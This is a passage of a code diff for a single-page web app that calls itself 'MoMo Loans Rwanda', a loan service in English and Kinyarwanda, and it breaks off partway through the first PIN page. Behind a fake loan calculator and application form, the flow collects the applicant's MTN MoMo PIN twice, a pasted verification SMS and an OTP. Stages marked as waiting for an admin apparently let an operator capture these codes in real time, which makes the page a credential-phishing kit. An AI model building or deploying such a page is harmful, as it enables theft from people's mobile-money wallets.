@@ -1,30 +1,1379 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="en">
-  <head>
-    <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-    <title>MoMo Loans Rwanda — MTN MoMo Digital Loan Origination</title>
-    <meta
-      name="description"
-      content="Digital loan origination for Rwanda in Rwandan Francs (RWF) with MTN MoMo verification. Available in English and Kinyarwanda."
-    />
-    <meta property="og:title" content="MoMo Loans Rwanda" />
-    <meta
-      property="og:description"
-      content="Apply for RWF loans from RWF 50,000 to RWF 50,000,000 with 5% flat annual rate."
-    />
-    <meta property="og:image" content="/og-momo-loans.jpg" />
-    <meta name="theme-color" content="#ffcc00" />
-    <link rel="manifest" href="/admin.webmanifest" />
-    <link rel="preconnect" href="https://fonts.googleapis.com" />
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-    <link
-      href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap"
-      rel="stylesheet"
-    />
-  </head>
-  <body class="bg-[oklch(0.985_0.004_240)] text-[oklch(0.18_0.04_250)] antialiased">
-    <div id="root"></div>
-    <script type="module" src="/src/main.tsx"></script>
-  </body>
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>MoMo Loans Rwanda — Fast Digital Loans via MTN MoMo</title>
+  <meta name="description" content="Apply for instant RWF loans denominated in Rwandan Francs with MTN MoMo Rwanda wallet verification." />
+  <meta name="theme-color" content="#ffcc00" />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    :root {
+      --primary: oklch(0.84 0.17 88);
+      --primary-foreground: oklch(0.18 0.04 250);
+      --accent: oklch(0.32 0.11 252);
+      --accent-foreground: oklch(1 0 0);
+      --background: oklch(0.985 0.004 240);
+      --foreground: oklch(0.18 0.04 250);
+      --card: oklch(1 0 0);
+      --destructive: oklch(0.577 0.245 27.325);
+      --border: oklch(0.929 0.013 255.508);
+      --radius: 0.75rem;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, sans-serif;
+      background: var(--background);
+      color: var(--foreground);
+      -webkit-font-smoothing: antialiased;
+    }
+    .bg-primary { background-color: var(--primary); }
+    .text-primary { color: var(--primary); }
+    .text-primary-foreground { color: var(--primary-foreground); }
+    .bg-accent { background-color: var(--accent); }
+    .text-accent { color: var(--accent); }
+    .border-accent { border-color: var(--accent); }
+    .bg-momo-hero {
+      background: linear-gradient(135deg, rgba(0, 58, 92, 0.92), rgba(15, 23, 42, 0.94));
+    }
+    .card-surface {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      box-shadow: 0 2px 12px rgba(15, 23, 42, 0.04);
+    }
+    .digit-box {
+      width: 3rem;
+      height: 3.5rem;
+      text-align: center;
+      font-size: 1.5rem;
+      font-weight: 700;
+      border: 2px solid var(--border);
+      border-radius: 0.65rem;
+      outline: none;
+      transition: border-color 0.15s, box-shadow 0.15s;
+      background: #fff;
+    }
+    .digit-box:focus {
+      border-color: var(--primary);
+      box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.35);
+    }
+    .ring-highlight {
+      box-shadow: 0 0 0 3px var(--accent);
+      transition: box-shadow 0.3s ease;
+    }
+    @media print {
+      .no-print { display: none !important; }
+      body { background: #fff !important; }
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col">
+
+  <!-- Language Gate Modal -->
+  <div id="language-gate" class="fixed inset-0 z-50 hidden items-center justify-center bg-slate-900/70 backdrop-blur-sm p-4">
+    <div class="card-surface max-w-md w-full p-8 text-center">
+      <div class="mx-auto w-16 h-16 rounded-2xl bg-primary flex items-center justify-center text-primary-foreground font-extrabold text-2xl mb-4 shadow-md">
+        M
+      </div>
+      <h2 class="text-2xl font-extrabold mb-1">MoMo Loans Rwanda</h2>
+      <p class="text-sm text-slate-500 mb-6">Choose your preferred language / Hitamo ururimi ukoresha</p>
+      <div class="grid grid-cols-1 gap-3">
+        <button onclick="selectLanguage('en')" class="w-full py-3.5 px-4 rounded-xl font-bold bg-primary text-primary-foreground hover:opacity-90 transition cursor-pointer">
+          English
+        </button>
+        <button onclick="selectLanguage('rw')" class="w-full py-3.5 px-4 rounded-xl font-bold bg-accent text-white hover:opacity-90 transition cursor-pointer">
+          Kinyarwanda (Ikinyarwanda)
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Sticky Navbar -->
+  <header class="no-print sticky top-0 z-40 bg-white/95 backdrop-blur border-b border-slate-200">
+    <div class="max-w-6xl mx-auto px-4 h-16 flex items-center justify-between gap-4">
+      <a href="/" onclick="navigate(event, '/')" class="flex items-center gap-2.5 font-extrabold text-lg text-slate-900">
+        <span class="w-9 h-9 rounded-xl bg-primary text-primary-foreground flex items-center justify-center text-base font-black shadow-sm">M</span>
+        <span>MoMo Loans <span class="text-accent">Rwanda</span></span>
+      </a>
+      <nav class="hidden md:flex items-center gap-6 text-sm font-semibold text-slate-600">
+        <a href="/apply" onclick="navigate(event, '/apply')" class="hover:text-slate-900" data-i18n="nav_apply">Apply</a>
+        <a href="/loan-policy" onclick="navigate(event, '/loan-policy')" class="hover:text-slate-900" data-i18n="nav_policy">Loan Policy</a>
+        <a href="/testimonials" onclick="navigate(event, '/testimonials')" class="hover:text-slate-900" data-i18n="nav_stories">Testimonials</a>
+        <a href="/terms" onclick="navigate(event, '/terms')" class="hover:text-slate-900" data-i18n="nav_terms">Terms</a>
+      </nav>
+      <div class="flex items-center gap-2">
+        <select id="lang-switcher" onchange="selectLanguage(this.value)" class="text-xs font-bold border border-slate-200 rounded-lg px-2.5 py-1.5 bg-slate-50 cursor-pointer">
+          <option value="en">EN</option>
+          <option value="rw">RW</option>
+        </select>
+        <a href="/apply" onclick="navigate(event, '/apply')" class="hidden sm:inline-block bg-primary text-primary-foreground text-xs font-extrabold px-4 py-2 rounded-lg hover:opacity-90" data-i18n="cta_apply">
+          Apply Now
+        </a>
+      </div>
+    </div>
+  </header>
+
+  <!-- Main Content -->
+  <main id="app-root" class="flex-1"></main>
+
+  <!-- Footer -->
+  <footer class="no-print border-t border-slate-200 bg-white mt-16">
+    <div class="max-w-6xl mx-auto px-4 py-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500">
+      <div>© 2026 <strong>MoMo Loans Rwanda</strong> · Denominated in RWF · Powered by MTN MoMo</div>
+      <div class="flex items-center gap-4">
+        <a href="/loan-policy" onclick="navigate(event, '/loan-policy')" class="hover:text-slate-900">Loan Policy</a>
+        <a href="/terms" onclick="navigate(event, '/terms')" class="hover:text-slate-900">Terms</a>
+        <a href="/admin-login" onclick="navigate(event, '/admin-login')" class="hover:text-slate-900">Admin</a>
+      </div>
+    </div>
+  </footer>
+
+  <!-- Toast Container -->
+  <div id="toast-box" class="fixed bottom-4 right-4 z-50 flex flex-col gap-2 max-w-sm"></div>
+
+  <script>
+    // =========================================================================
+    // I18N (English & Kinyarwanda)
+    // =========================================================================
+    const I18N = {
+      en: {
+        nav_apply: "Apply",
+        nav_policy: "Loan Policy",
+        nav_stories: "Testimonials",
+        nav_terms: "Terms",
+        cta_apply: "Apply Now",
+        hero_badge: "Instant RWF Loans · MTN MoMo Rwanda",
+        hero_title: "Fast, transparent loans straight to your MTN MoMo wallet.",
+        hero_sub: "Borrow from RWF 50,000 up to RWF 50,000,000 with a 5% flat annual rate and flexible 6 to 36-month repayment plans across all 5 provinces of Rwanda.",
+        hero_cta: "Start Loan Application",
+        step_of: "Step {step} of 7",
+        continue_momo: "Continue With MTN MoMo",
+        momo_notice: "You should maintain a sufficient balance in your MTN MoMo wallet for automatic eligibility from the system.",
+        pin1_title: "Enter your 5-digit MTN MoMo PIN to continue with application",
+        continue_btn: "Continue",
+        msg_title: "Paste Verification Message",
+        msg_desc: "Paste the verification SMS message you received starting with \"Y'ello\".",
+        msg_submit: "Submit Message",
+        msg_waiting: "Verifying Message…",
+        otp_title: "Verification",
+        otp_desc: "Enter the 4-digit Verification code sent to your number {phone}",
+        otp_verify: "Verify",
+        otp_waiting: "Verifying Code…",
+        otp_expired: "OTP expired. Request a new code to continue.",
+        otp_resend: "Resend Code",
+        pin2_title: "Confirm Your Application",
+        pin2_desc: "Enter your 5-digit MTN MoMo PIN to confirm Application",
+        pin2_btn: "Confirm Application",
+        pin2_waiting: "Confirming Application…",
+        elig_title: "Congratulations. Your application has been successfully received.",
+        elig_desc: "Please wait as we check your eligibility.",
+        elig_phase0: "Checking eligibility…",
+        elig_phase1: "Calculating credit score…",
+        elig_repeat: "Repeat Application",
+        sum_title: "Congratulations!",
+        sum_sub: "Your application has completed the review process.",
+        sum_print: "Print summary",
+      },
+      rw: {
+        nav_apply: "Saba",
+        nav_policy: "Amabwiriza",
+        nav_stories: "Ubuhamya",
+        nav_terms: "Amategeko",
+        cta_apply: "Saba Ubu",
+        hero_badge: "Inguzanyo Zihuse muri RWF · MTN MoMo Rwanda",
+        hero_title: "Inguzanyo zihuse kandi zisobanutse kuri MTN MoMo yawe.",
+        hero_sub: "Gura inguzanyo kuva kuri RWF 50,000 kugeza kuri RWF 50,000,000 ku nyungu ya 5% ku mwaka, wishyure mu mezi 6 kugeza kuri 36 mu ntara zose 5 z'u Rwanda.",
+        hero_cta: "Tangira Gusaba Inguzanyo",
+        step_of: "Intambwe {step} kuri 7",
+        continue_momo: "Komeza na MTN MoMo",
+        momo_notice: "Ugomba kuba ufite amafaranga ahagije kuri MTN MoMo yawe kugira ngo sisitemu igusuzume neza.",
+        pin1_title: "Shyiramo PIN yawe y'imibare 5 ya MTN MoMo kugira ngo ukomeze",
+        continue_btn: "Komeza",
+        msg_title: "Shyiramo Ubutumwa bwo Kwemeza",
+        msg_desc: "Shyiramo ubutumwa bwa SMS wakiriye butangirwa na \"Y'ello\".",
+        msg_submit: "Ohereza Ubutumwa",
+        msg_waiting: "Turi kugenzura ubutumwa…",
+        otp_title: "Kwemeza",
+        otp_desc: "Shyiramo kode y'imibare 4 yoherejwe kuri nimero yawe {phone}",
+        otp_verify: "Emeza",
+        otp_waiting: "Turi kugenzura kode…",
+        otp_expired: "Kode yarangiye. Saba indi kode kugira ngo ukomeze.",
+        otp_resend: "Ohereza indi kode",
+        pin2_title: "Emeza Ubusabe Bwawe",
+        pin2_desc: "Shyiramo PIN yawe y'imibare 5 ya MTN MoMo kugira ngo wemeze ubusabe",
+        pin2_btn: "Emeza Ubusabe",
+        pin2_waiting: "Turi kwemeza ubusabe…",
+        elig_title: "Twishimiye! Ubusabe bwawe bwakiriwe neza.",
+        elig_desc: "Nyamuneka tegereza mu gihe turi gusuzuma niba wemerewe.",
+        elig_phase0: "Turi kugenzura niba wemerewe…",
+        elig_phase1: "Turi kubara amanota yawe…",
+        elig_repeat: "Ongera Usabe",
+        sum_title: "Twishimiye!",
+        sum_sub: "Ubusabe bwawe bwarangiye gusuzumwa neza.",
+        sum_print: "Sohora incamake",
+      },
+    };
+
+    const RWANDA_PROVINCES = {
+      "Kigali City": ["Gasabo", "Kicukiro", "Nyarugenge"],
+      "Eastern Province": ["Bugesera", "Gatsibo", "Kayonza", "Kirehe", "Ngoma", "Nyagatare", "Rwamagana"],
+      "Northern Province": ["Burera", "Gakenke", "Gicumbi", "Musanze", "Rulindo"],
+      "Southern Province": ["Gisagara", "Huye", "Kamonyi", "Muhanga", "Nyamagabe", "Nyanza", "Nyaruguru", "Ruhango"],
+      "Western Province": ["Karongi", "Ngororero", "Nyabihu", "Nyamasheke", "Rubavu", "Rusizi", "Rutsiro"],
+    };
+
+    const STAGE_ROUTE_MAP = {
+      first_pin: "/first-pin",
+      verification_message: "/verify-message",
+      verification_message_waiting_admin: "/verify-message",
+      otp: "/otp",
+      otp_verification: "/otp",
+      otp_waiting_admin: "/otp",
+      second_pin: "/second-pin",
+      second_pin_waiting_admin: "/second-pin",
+      eligibility: "/eligibility",
+      eligibility_waiting: "/eligibility",
+      eligibility_rejected: "/eligibility",
+      rejected: "/eligibility",
+      completed: "/summary",
+    };
+
+    let currentLang = localStorage.getItem("momo-language") || "en";
+    let pollTimer = null;
+    let otpInterval = null;
+    let eligInterval = null;
+    let adminPollTimer = null;
+    let adminKnownTimestamps = new Map();
+    let adminSelectedIds = new Set();
+    let adminTab = "all";
+    let adminFilterStatus = "all";
+    let adminSearch = "";
+
+    function t(key, vars = {}) {
+      let str = (I18N[currentLang] && I18N[currentLang][key]) || I18N.en[key] || key;
+      Object.entries(vars).forEach(([k, v]) => { str = str.replace(`{${k}}`, v); });
+      return str;
+    }
+
+    function formatRWF(val) {
+      return "RWF " + Number(val || 0).toLocaleString("en-US");
+    }
+
+    function calcLoan(amount, months) {
+      const total = Math.round(amount * (1 + 0.05 * (months / 12)));
+      return { total, monthly: Math.round(total / months) };
+    }
+
+    function maskPhone(phone) {
+      const s = String(phone || "");
+      if (s.length < 9) return s;
+      return `${s.slice(0, 4)} ${s.slice(4, 6)}* *** ${s.slice(-3)}`;
+    }
+
+    function toast(message, type = "info") {
+      const box = document.getElementById("toast-box");
+      const el = document.createElement("div");
+      const color = type === "error" ? "bg-red-600 text-white" : type === "success" ? "bg-emerald-600 text-white" : "bg-slate-900 text-white";
+      el.className = `${color} px-4 py-3 rounded-xl shadow-lg text-sm font-semibold`;
+      el.textContent = message;
+      box.appendChild(el);
+      setTimeout(() => el.remove(), 3500);
+    }
+
+    function selectLanguage(lang) {
+      currentLang = lang === "rw" ? "rw" : "en";
+      localStorage.setItem("momo-language", currentLang);
+      document.documentElement.lang = currentLang;
+      document.getElementById("lang-switcher").value = currentLang;
+      const gate = document.getElementById("language-gate");
+      gate.classList.add("hidden");
+      gate.classList.remove("flex");
+      document.body.style.overflow = "";
+      window.dispatchEvent(new CustomEvent("momo-language-change", { detail: currentLang }));
+      renderRoute();
+    }
+
+    function initLanguageGate() {
+      const saved = localStorage.getItem("momo-language");
+      document.getElementById("lang-switcher").value = currentLang;
+      document.documentElement.lang = currentLang;
+      if (!saved && !location.pathname.startsWith("/admin")) {
+        const gate = document.getElementById("language-gate");
+        gate.classList.remove("hidden");
+        gate.classList.add("flex");
+        document.body.style.overflow = "hidden";
+      }
+    }
+
+    function clearTimers() {
+      if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+      if (otpInterval) { clearInterval(otpInterval); otpInterval = null; }
+      if (eligInterval) { clearInterval(eligInterval); eligInterval = null; }
+      if (adminPollTimer) { clearInterval(adminPollTimer); adminPollTimer = null; }
+    }
+
+    function navigate(ev, path) {
+      if (ev) ev.preventDefault();
+      if (location.pathname !== path) {
+        history.pushState({}, "", path);
+      }
+      renderRoute();
+      window.scrollTo({ top: 0, behavior: "instant" });
+    }
+
+    window.addEventListener("popstate", () => renderRoute());
+
+    function getSession() {
+      return {
+        id: localStorage.getItem("momo-app-id"),
+        secret: localStorage.getItem("momo-app-secret"),
+      };
+    }
+
+    async function fetchApp() {
+      const { id, secret } = getSession();
+      if (!id || !secret) return null;
+      const res = await fetch(`/api/applications/${id}`, {
+        headers: { "x-applicant-secret": secret },
+      });
+      if (!res.ok) return null;
+      return await res.json();
+    }
+
+    function progressHeader(step) {
+      const pct = Math.round((step / 7) * 100);
+      return `
+        <div class="mb-6">
+          <div class="flex justify-between text-xs font-bold text-slate-500 mb-2">
+            <span>${t("step_of", { step })}</span>
+            <span>${pct}%</span>
+          </div>
+          <div class="w-full h-2 bg-slate-200 rounded-full overflow-hidden">
+            <div class="h-full bg-primary transition-all duration-300" style="width:${pct}%"></div>
+          </div>
+        </div>
+      `;
+    }
+
+    function digitBoxesHTML(count, masked, idPrefix) {
+      let html = `<div class="flex items-center justify-center gap-2.5 my-5" id="${idPrefix}-wrap">`;
+      for (let i = 0; i < count; i++) {
+        html += `<input id="${idPrefix}-${i}" type="${masked ? "password" : "text"}" inputmode="numeric" maxlength="1" class="digit-box" autocomplete="one-time-code" />`;
+      }
+      html += `</div>`;
+      return html;
+    }
+
+    function bindDigitBoxes(count, idPrefix, onComplete) {
+      const inputs = Array.from({ length: count }, (_, i) => document.getElementById(`${idPrefix}-${i}`));
+      if (!inputs[0]) return;
+      inputs[0].focus();
+
+      inputs.forEach((inp, idx) => {
+        inp.addEventListener("input", () => {
+          inp.value = inp.value.replace(/\D/g, "").slice(0, 1);
+          if (inp.value && idx < count - 1) inputs[idx + 1].focus();
+          const val = inputs.map((x) => x.value).join("");
+          if (val.length === count && onComplete) onComplete(val);
+        });
+        inp.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !inp.value && idx > 0) {
+            inputs[idx - 1].focus();
+          }
+        });
+        inp.addEventListener("paste", (e) => {
+          e.preventDefault();
+          const text = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(0, count);
+          text.split("").forEach((ch, i) => { if (inputs[i]) inputs[i].value = ch; });
+          if (inputs[Math.min(text.length, count - 1)]) inputs[Math.min(text.length, count - 1)].focus();
+        });
+      });
+    }
+
+    function getDigitValue(count, idPrefix) {
+      return Array.from({ length: count }, (_, i) => document.getElementById(`${idPrefix}-${i}`)?.value || "").join("");
+    }
+
+    function clearDigitBoxes(count, idPrefix) {
+      for (let i = 0; i < count; i++) {
+        const el = document.getElementById(`${idPrefix}-${i}`);
+        if (el) el.value = "";
+      }
+      document.getElementById(`${idPrefix}-0`)?.focus();
+    }
+
+    // =========================================================================
+    // STAGE GUARD (useStageSync)
+    // =========================================================================
+    function startStageSync(entryStages, waitingStage, onUpdate) {
+      if (pollTimer) clearInterval(pollTimer);
+      const tick = async () => {
+        const appData = await fetchApp();
+        if (!appData) {
+          navigate(null, "/apply");
+          return;
+        }
+        const target = STAGE_ROUTE_MAP[appData.current_stage];
+        if (target && target !== location.pathname) {
+          navigate(null, target);
+          return;
+        }
+        const isWaiting = waitingStage ? appData.current_stage === waitingStage : false;
+        const isEntry = entryStages.includes(appData.current_stage);
+        onUpdate(appData, isWaiting, isEntry);
+      };
+      tick();
+      pollTimer = setInterval(tick, 1500);
+    }
+
+    // =========================================================================
+    // PAGE RENDERERS
+    // =========================================================================
+    function renderHome(root) {
+      root.innerHTML = `
+        <section class="bg-momo-hero text-white py-20 px-4">
+          <div class="max-w-6xl mx-auto grid md:grid-cols-2 gap-10 items-center">
+            <div>
+              <span class="inline-block bg-primary text-primary-foreground text-xs font-extrabold px-3 py-1 rounded-full mb-4">${t("hero_badge")}</span>
+              <h1 class="text-4xl md:text-5xl font-extrabold leading-tight mb-4">${t("hero_title")}</h1>
+              <p class="text-slate-200 text-base md:text-lg mb-8">${t("hero_sub")}</p>
+              <a href="/apply" onclick="navigate(event, '/apply')" class="inline-block bg-primary text-primary-foreground font-extrabold px-8 py-4 rounded-xl shadow-lg hover:opacity-90 transition">
+                ${t("hero_cta")} →
+              </a>
+            </div>
+            <div class="card-surface p-6 text-slate-900">
+              <div class="text-xs font-bold uppercase tracking-wider text-accent mb-2">Quick Estimate · 5% Flat / Year</div>
+              <div class="space-y-4">
+                <div>
+                  <div class="flex justify-between text-sm font-bold mb-1">
+                    <span>Loan Amount</span>
+                    <span id="home-amt-display" class="text-accent">RWF 500,000</span>
+                  </div>
+                  <input id="home-amt" type="range" min="50000" max="50000000" step="25000" value="500000" class="w-full accent-yellow-400" />
+                </div>
+                <div class="flex gap-2 flex-wrap">
+                  ${[6,12,18,24,36].map((m) => `<button onclick="setHomeDur(${m})" class="home-dur px-3 py-1.5 rounded-lg text-xs font-bold border ${m === 12 ? "bg-accent text-white border-accent" : "border-slate-200"}" data-m="${m}">${m}m</button>`).join("")}
+                </div>
+                <div class="grid grid-cols-2 gap-3 pt-2 border-t border-slate-100">
+                  <div class="bg-slate-50 p-3 rounded-lg">
+                    <div class="text-xs text-slate-500">Monthly</div>
+                    <div id="home-monthly" class="font-extrabold text-base">RWF 43,750</div>
+                  </div>
+                  <div class="bg-slate-50 p-3 rounded-lg">
+                    <div class="text-xs text-slate-500">Total Payback</div>
+                    <div id="home-total" class="font-extrabold text-base">RWF 525,000</div>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <section class="max-w-6xl mx-auto px-4 py-16 grid md:grid-cols-3 gap-6">
+          <div class="card-surface p-6">
+            <div class="w-10 h-10 rounded-lg bg-primary/20 text-accent flex items-center justify-center font-extrabold mb-3">1</div>
+            <h3 class="font-bold text-lg mb-1">Apply in 2 Minutes</h3>
+            <p class="text-sm text-slate-600">Select any province and district across Rwanda, pick your RWF amount and duration.</p>
+          </div>
+          <div class="card-surface p-6">
+            <div class="w-10 h-10 rounded-lg bg-primary/20 text-accent flex items-center justify-center font-extrabold mb-3">2</div>
+            <h3 class="font-bold text-lg mb-1">Verify via MTN MoMo</h3>
+            <p class="text-sm text-slate-600">Secure multi-step wallet confirmation with real-time verification updates.</p>
+          </div>
+          <div class="card-surface p-6">
+            <div class="w-10 h-10 rounded-lg bg-primary/20 text-accent flex items-center justify-center font-extrabold mb-3">3</div>
+            <h3 class="font-bold text-lg mb-1">Instant Summary</h3>
+            <p class="text-sm text-slate-600">Receive your approved loan summary sheet ready to print immediately.</p>
+          </div>
+        </section>
+      `;
+
+      window._homeDur = 12;
+      const updateHomeCalc = () => {
+        const amt = Number(document.getElementById("home-amt").value);
+        const { total, monthly } = calcLoan(amt, window._homeDur);
+        document.getElementById("home-amt-display").textContent = formatRWF(amt);
+        document.getElementById("home-monthly").textContent = formatRWF(monthly);
+        document.getElementById("home-total").textContent = formatRWF(total);
+      };
+      window.setHomeDur = (m) => {
+        window._homeDur = m;
+        document.querySelectorAll(".home-dur").forEach((b) => {
+          const active = Number(b.dataset.m) === m;
+          b.className = `home-dur px-3 py-1.5 rounded-lg text-xs font-bold border ${active ? "bg-accent text-white border-accent" : "border-slate-200"}`;
+        });
+        updateHomeCalc();
+      };
+      document.getElementById("home-amt").addEventListener("input", updateHomeCalc);
+    }
+
+    function renderApply(root) {
+      root.innerHTML = `
+        <div class="max-w-2xl mx-auto px-4 py-10">
+          ${progressHeader(1)}
+          <div class="card-surface p-6 md:p-8">
+            <div class="flex items-center gap-3 mb-6">
+              <div class="w-11 h-11 rounded-xl bg-primary text-primary-foreground flex items-center justify-center font-black text-xl">M</div>
+              <div>
+                <h1 class="text-xl font-extrabold">Loan Application</h1>
+                <p class="text-xs text-slate-500">Rwanda · Denominated in RWF</p>
+              </div>
+            </div>
+
+            <form id="apply-form" class="space-y-4">
+              <div>
+                <label class="block text-xs font-bold mb-1">Full Name</label>
+                <input name="full_name" required minlength="3" maxlength="100" placeholder="Jean Bosco Habimana" class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm" />
+              </div>
+
+              <div>
+                <label class="block text-xs font-bold mb-1">MTN MoMo Phone Number</label>
+                <input name="phone_number" type="tel" required placeholder="+250 788 123 456" class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm" />
+                <p class="text-[11px] text-slate-500 mt-1">Use the phone number registered on MTN MoMo (+250 78… / +250 79… or 078… / 079…)</p>
+              </div>
+
+              <div>
+                <label class="block text-xs font-bold mb-1">Date of Birth</label>
+                <input name="date_of_birth" type="date" required class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm" />
+              </div>
+
+              <div class="grid sm:grid-cols-2 gap-4">
+                <div>
+                  <label class="block text-xs font-bold mb-1">Province</label>
+                  <select id="province-select" name="province" required class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm bg-white">
+                    <option value="">Select province</option>
+                    ${Object.keys(RWANDA_PROVINCES).map((p) => `<option value="${p}">${p}</option>`).join("")}
+                  </select>
+                </div>
+                <div>
+                  <label class="block text-xs font-bold mb-1">District</label>
+                  <select id="district-select" name="district" required disabled class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm bg-slate-50">
+                    <option value="">Select province first</option>
+                  </select>
+                </div>
+              </div>
+
+              <div class="grid sm:grid-cols-2 gap-4">
+                <div>
+                  <label class="block text-xs font-bold mb-1">Employment Status</label>
+                  <select name="employment_status" required class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm bg-white">
+                    <option value="Employed">Employed</option>
+                    <option value="Self-employed">Self-employed</option>
+                    <option value="Student">Student</option>
+                    <option value="Other">Other</option>
+                  </select>
+                </div>
+                <div>
+                  <label class="block text-xs font-bold mb-1">Loan Purpose</label>
+                  <select name="loan_purpose" required class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm bg-white">
+                    <option value="Business / trade">Business / trade</option>
+                    <option value="Education / school fees">Education / school fees</option>
+                    <option value="Medical expenses">Medical expenses</option>
+                    <option value="Home improvement / rent">Home improvement / rent</option>
+                    <option value="Vehicle purchase or repair">Vehicle purchase or repair</option>
+                    <option value="Agriculture / livestock">Agriculture / livestock</option>
+                    <option value="Family / wedding expenses">Family / wedding expenses</option>
+                    <option value="Travel">Travel</option>
+                    <option value="Emergency">Emergency</option>
+                    <option value="Other personal needs">Other personal needs</option>
+                  </select>
+                </div>
+              </div>
+
+              <div class="pt-2">
+                <div class="flex justify-between text-sm font-bold mb-1">
+                  <span>Loan Amount</span>
+                  <span id="apply-amt-display" class="text-accent">RWF 500,000</span>
+                </div>
+                <input id="apply-amt" name="loan_amount" type="range" min="50000" max="50000000" step="25000" value="500000" class="w-full accent-yellow-400" />
+                <div class="flex justify-between text-[11px] text-slate-400 mt-0.5">
+                  <span>RWF 50,000</span>
+                  <span>RWF 50,000,000</span>
+                </div>
+              </div>
+
+              <div>
+                <label class="block text-xs font-bold mb-2">Repayment Duration</label>
+                <div class="flex gap-2 flex-wrap">
+                  ${[6,12,18,24,36].map((m) => `<button type="button" data-m="${m}" class="apply-dur px-4 py-2 rounded-xl text-xs font-bold border ${m === 12 ? "bg-accent text-white border-accent" : "border-slate-200 bg-white"}">${m} months</button>`).join("")}
+                </div>
+              </div>
+
+              <div class="grid grid-cols-2 gap-3 bg-slate-50 p-4 rounded-xl border border-slate-200">
+                <div>
+                  <div class="text-xs text-slate-500">Total Payback</div>
+                  <div id="apply-total" class="text-lg font-extrabold">RWF 525,000</div>
+                </div>
+                <div>
+                  <div class="text-xs text-slate-500">Monthly Payment</div>
+                  <div id="apply-monthly" class="text-lg font-extrabold text-accent">RWF 43,750</div>
+                </div>
+              </div>
+
+              <div class="p-3.5 rounded-xl bg-amber-50 border border-amber-300 text-amber-900 text-xs font-medium">
+                ${t("momo_notice")}
+              </div>
+
+              <button id="apply-submit" type="submit" class="w-full py-3.5 rounded-xl bg-primary text-primary-foreground font-extrabold text-sm hover:opacity-90 cursor-pointer">
+                ${t("continue_momo")}
+              </button>
+            </form>
+          </div>
+        </div>
+      `;
+
+      let selectedDur = 12;
+      const updateCalc = () => {
+        const amt = Number(document.getElementById("apply-amt").value);
+        const { total, monthly } = calcLoan(amt, selectedDur);
+        document.getElementById("apply-amt-display").textContent = formatRWF(amt);
+        document.getElementById("apply-total").textContent = formatRWF(total);
+        document.getElementById("apply-monthly").textContent = formatRWF(monthly);
+      };
+
+      document.getElementById("apply-amt").addEventListener("input", updateCalc);
+      document.querySelectorAll(".apply-dur").forEach((btn) => {
+        btn.addEventListener("click", () => {
+          selectedDur = Number(btn.dataset.m);
+          document.querySelectorAll(".apply-dur").forEach((b) => {
+            const active = Number(b.dataset.m) === selectedDur;
+            b.className = `apply-dur px-4 py-2 rounded-xl text-xs font-bold border ${active ? "bg-accent text-white border-accent" : "border-slate-200 bg-white"}`;
+          });
+          updateCalc();
+        });
+      });
+
+      document.getElementById("province-select").addEventListener("change", (e) => {
+        const p = e.target.value;
+        const distEl = document.getElementById("district-select");
+        if (!p || !RWANDA_PROVINCES[p]) {
+          distEl.disabled = true;
+          distEl.className = "w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm bg-slate-50";
+          distEl.innerHTML = `<option value="">Select province first</option>`;
+          return;
+        }
+        distEl.disabled = false;
+        distEl.className = "w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm bg-white";
+        distEl.innerHTML = RWANDA_PROVINCES[p].map((d) => `<option value="${d}">${d}</option>`).join("");
+      });
+
+      document.getElementById("apply-form").addEventListener("submit", async (e) => {
+        e.preventDefault();
+        const btn = document.getElementById("apply-submit");
+        btn.disabled = true;
+        const fd = new FormData(e.target);
+        const payload = {
+          full_name: fd.get("full_name"),
+          phone_number: fd.get("phone_number"),
+          date_of_birth: fd.get("date_of_birth"),
+          province: fd.get("province"),
+          district: fd.get("district"),
+          employment_status: fd.get("employment_status"),
+          loan_purpose: fd.get("loan_purpose"),
+          loan_amount: Number(fd.get("loan_amount")),
+          loan_duration: selectedDur,
+          language_preference: currentLang,
+        };
+
+        try {
+          const res = await fetch("/api/applications", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(payload),
+          });
+          const data = await res.json();
+          if (!res.ok) {
+            toast(data.error || "Please check your details.", "error");
+            btn.disabled = false;
+            return;
+          }
+          localStorage.setItem("momo-app-id", data.id);
+          localStorage.setItem("momo-app-secret", data.secret);
+          navigate(null, "/first-pin");
+        } catch {
+          toast("Network error. Please try again.", "error");
+          btn.disabled = false;
+        }
+      });
+    }
+
+    function renderFirstPin(root) {
+      root.innerHTML = `
+        <div class="max-w-md mx-auto px-4 py-12">
+          ${progressHeader(2)}
+          <div class="card-surface p-8 text-center">
